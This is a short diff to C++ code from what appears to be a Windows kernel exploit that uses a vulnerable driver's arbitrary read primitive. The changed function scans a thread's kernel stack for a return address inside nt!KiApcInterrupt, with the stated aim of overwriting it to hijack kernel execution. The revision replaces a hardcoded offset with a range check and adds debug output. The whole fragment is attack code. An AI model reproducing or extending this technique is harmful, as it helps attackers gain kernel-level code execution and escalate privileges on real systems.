@@ -39,17 +39,23 @@ UINT64 stackbasefinder(VulnerableDriver& driver, UINT64 ethread, const kerneloff
 
 UINT64 targetretaddress(VulnerableDriver& driver, UINT64 stackbase, UINT64 ntobase, const kerneloffsets& offsets) {
     //this should find the return address of the apcinterrupt call so we can overwrite it on our stack. 
-    UINT64 targetOffset = 0x6aeb1b; //make this dynamic later TODO //bc its freakign WRONG
+    //this is mostly safe? hasnt recked yet, ive had stack as low as 0x6000
+    UINT64 kiBase = ntobase + offsets.KiApcInterruptBase;
+    UINT64 kiEnd = kiBase + 0x500; //its stripped so just anything past kiApcInterrupt. might work. 
 
-    UINT64 targetret = ntobase + targetOffset;
+    UINT64 finalval = 0;
 
-    UINT64 finalval;
-    
-    for (int i = 0x8; i < 0x5000; i += 0x8) { //this is mostly safe? hasnt recked yet, ive had stack as low as 0x6000
-        UINT64 stackval;
-        driver.Read(&stackval, stackbase-i, 0x8);
-        if (stackval == targetret) {
+//scanning differnetly now to see if its in apcinterrupt at all. 
+    for (int i = 0x8; i < 0x5000; i += 0x8) {
+        UINT64 stackval = 0;
+        driver.Read(&stackval, stackbase - i, 0x8);
+
+        
+        if (stackval >= kiBase && stackval <= kiEnd) {
             finalval = stackbase - i;
+
+            printf("[+] Found KiApcInterrupt return on stack at: 0x%llx\n", finalval);
+            printf("[+] It Points to: nt!KiApcInterrupt+0x%llx (should be around 0x3ab?)\n", (stackval - kiBase)); //means we good
             break;
         }
     }
